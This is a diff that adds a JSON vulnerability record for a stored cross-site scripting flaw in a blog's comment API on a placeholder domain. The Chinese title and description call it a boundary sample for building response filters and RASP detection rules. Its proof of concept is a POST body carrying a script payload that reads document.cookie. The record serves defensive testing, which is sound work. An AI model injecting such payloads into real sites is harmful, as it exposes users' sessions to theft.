@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0039",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "评论接口 JSON 报文存储型 XSS",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "blog.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://blog.example.com/api/comment",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/json",
+      "Referer": "https://blog.example.com/"
+    },
+    "query": {},
+    "body": "{\"comment\": \"<script>alert(document.cookie)</script>\"}",
+    "client_ip": "198.51.100.180"
+  },
+  "description": "边界样本：JSON 报文体 XSS 载荷，生成响应过滤与 RASP 检测规则"
+}
